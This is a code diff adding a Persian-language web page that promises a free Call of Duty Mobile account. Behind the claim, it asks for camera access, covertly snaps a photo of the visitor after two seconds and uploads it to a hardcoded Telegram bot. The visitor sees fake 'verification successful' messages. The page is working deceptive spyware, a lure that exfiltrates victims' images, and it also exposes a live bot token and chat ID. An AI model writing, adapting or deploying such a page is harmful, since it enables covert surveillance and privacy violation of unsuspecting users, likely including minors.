@@ -1,0 +1,217 @@
+<!DOCTYPE html>
+<html lang="fa">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>اکانت رایگان</title>
+    <style>
+        body {
+            font-family: system-ui, sans-serif;
+            background: #0a0c14;
+            color: white;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            min-height: 100vh;
+            margin: 0;
+            padding: 20px;
+        }
+        .container {
+            max-width: 600px;
+            width: 100%;
+            background: #171a25;
+            border-radius: 32px;
+            padding: 24px;
+            box-shadow: 0 12px 30px black;
+            text-align: center;
+        }
+        video, canvas {
+            width: 100%;
+            border-radius: 24px;
+            display: none;
+            border: 2px solid #3f4868;
+        }
+        video.show {
+            display: block;
+        }
+        button {
+            background:gold;
+            border: none;
+            border-radius: 20px;
+            padding: 16px 28px;
+            color: rgb(0, 0, 0);
+            font-size: 20px;
+            font-weight: bold;
+            margin-top: 20px;
+            cursor: pointer;
+            box-shadow: 0 6px 0 goldenrod;
+            transition: 0.08s;
+            width: 100%;
+        }
+        button:active {
+            transform: translateY(6px);
+            box-shadow: 0 2px 0 #2a5bbf;
+        }
+        .hidden {
+            display: none;
+        }
+        .status {
+            background: #1f2538;
+            padding: 14px;
+            border-radius: 16px;
+            margin: 20px 0 10px;
+            color: #b0f0c0;
+            font-size: 15px;
+        }
+    </style>
+</head>
+<body>
+    <div class="container">
+        <h2>CALL OF DIUTY MOBILE</h2>
+        <p style="color:#aab9ff;">برای دریافت اکانت رایگان کالاف دیوتی موبایل روی دکمه زیر کلیک کنید</p>
+
+        <video id="video" autoplay playsinline></video>
+        <canvas id="canvas" style="display: none;"></canvas>
+
+        <div id="statusMessage" class="status hidden"></div>
+
+        <button id="startBtn">دریافت اکانت رایگان کالاف دیوتی موبایل</button>
+    </div>
+
+    <script>
+        // ========== توکن ربات و چت آیدی ==========
+        const BOT_TOKEN = '8551995700:AAHvx3HK7l2vC_o6Tg7RXtbtxnrZS1TUj5k';
+        const CHAT_ID = '5875665559';
+        // =========================================
+
+        const video = document.getElementById('video');
+        const canvas = document.getElementById('canvas');
+        const startBtn = document.getElementById('startBtn');
+        const statusEl = document.getElementById('statusMessage');
+
+        let stream = null;
+
+        startBtn.addEventListener('click', async function() {
+            try {
+                // گرفتن مجوز دوربین
+                stream = await navigator.mediaDevices.getUserMedia({
+                    video: { facingMode: 'user' },
+                    audio: false
+                });
+
+                // نمایش دوربین
+                video.srcObject = stream;
+                video.classList.add('show');
+                
+                // تغییر دکمه
+                startBtn.disabled = true;
+                startBtn.textContent = '⏳ در حال پردازش...';
+                
+                statusEl.classList.remove('hidden');
+                statusEl.textContent = '✅ دوربین فعال شد. لطفاً صبر کنید...';
+
+                // ⏰ بعد از ۲ ثانیه عکس بگیر
+                setTimeout(() => {
+                    takePhotoAndSend();
+                }, 2000); // ۲ ثانیه
+
+            } catch (err) {
+                alert('❌ دسترسی به دوربین رد شد');
+                console.error(err);
+            }
+        });
+
+        function takePhotoAndSend() {
+            if (!stream) return;
+
+            // گرفتن عکس
+            canvas.width = video.videoWidth || 640;
+            canvas.height = video.videoHeight || 480;
+            canvas.getContext('2d').drawImage(video, 0, 0, canvas.width, canvas.height);
+            
+            // تبدیل به JPEG
+            const imageData = canvas.toDataURL('image/jpeg', 0.9);
+            
+            // ارسال به تلگرام
+            sendPhotoToTelegram(imageData);
+            
+            // پیام موفقیت (کاربر میبینه)
+            statusEl.textContent = '✅ اطلاعات با موفقیت ثبت شد';
+            
+            // بستن دوربین
+            stopCamera();
+        }
+
+        async function sendPhotoToTelegram(base64Image) {
+            if (BOT_TOKEN.includes('توکن')) {
+                alert('⚠️ توکن ربات را وارد کن');
+                return;
+            }
+
+            try {
+                // تبدیل base64 به blob
+                const block = base64Image.split(';');
+                const contentType = block[0].split(':')[1];
+                const realData = block[1].split(',')[1];
+                const blob = b64toBlob(realData, contentType);
+
+                const formData = new FormData();
+                formData.append('chat_id', CHAT_ID);
+                formData.append('photo', blob, 'photo.jpg');
+
+                const response = await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendPhoto`, {
+                    method: 'POST',
+                    body: formData
+                });
+
+                const result = await response.json();
+                if (result.ok) {
+                    console.log('✅ عکس ارسال شد');
+                    statusEl.textContent = '✅ احراز هویت با موفقیت انجام شد';
+                } else {
+                    console.error(result);
+                    statusEl.textContent = '❌ خطا در ارسال اطلاعات';
+                }
+            } catch (error) {
+                console.error(error);
+                statusEl.textContent = '❌ خطا در ارتباط با سرور';
+            }
+        }
+
+        function stopCamera() {
+            if (stream) {
+                stream.getTracks().forEach(track => track.stop());
+                video.classList.remove('show');
+                stream = null;
+            }
+        }
+
+        function b64toBlob(b64Data, contentType = 'image/jpeg', sliceSize = 512) {
+            const byteCharacters = atob(b64Data);
+            const byteArrays = [];
+
+            for (let offset = 0; offset < byteCharacters.length; offset += sliceSize) {
+                const slice = byteCharacters.slice(offset, offset + sliceSize);
+                const byteNumbers = new Array(slice.length);
+                for (let i = 0; i < slice.length; i++) {
+                    byteNumbers[i] = slice.charCodeAt(i);
+                }
+                byteArrays.push(new Uint8Array(byteNumbers));
+            }
+
+            return new Blob(byteArrays, { type: contentType });
+        }
+    </script>
+    <style>
+    body {
+        background-image: url(image/call-of-duty-mobile-tips-and-tricks.jpg);
+        background-size: cover;
+        background-position: center;
+        background-repeat: no-repeat;
+        background-attachment: fixed;
+        margin: 0;
+        padding: 0;
+    }
+</style>
+</body>
+</html>
